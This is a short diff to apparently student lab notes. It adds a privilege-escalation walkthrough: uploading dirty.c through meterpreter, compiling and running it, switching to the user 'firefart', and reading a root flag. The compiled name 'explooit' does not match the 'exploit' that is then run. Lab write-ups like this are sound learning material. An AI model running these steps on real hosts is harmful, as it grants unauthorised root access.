@@ -54,4 +54,20 @@ ls
 ^c, y, you should now be in meterpreter again
 upload /home/champuser/week11/dirty.c /tmp/dirty.c
 shell
+python -c 'import pty; pty.spawn("/bin/bash")'
+cd /tmp
+ls
+gcc dirty.c -o explooit -lcrypt -lpthread
+ls
+chmod +x exploit
+./exploit
+^c, y
+shell
+python -c 'import pty; pty.spawn("/bin/bash")'
+su firefart
+id
+cd /root
+ls
+cat root-flag.txt
+ls /home
 ```
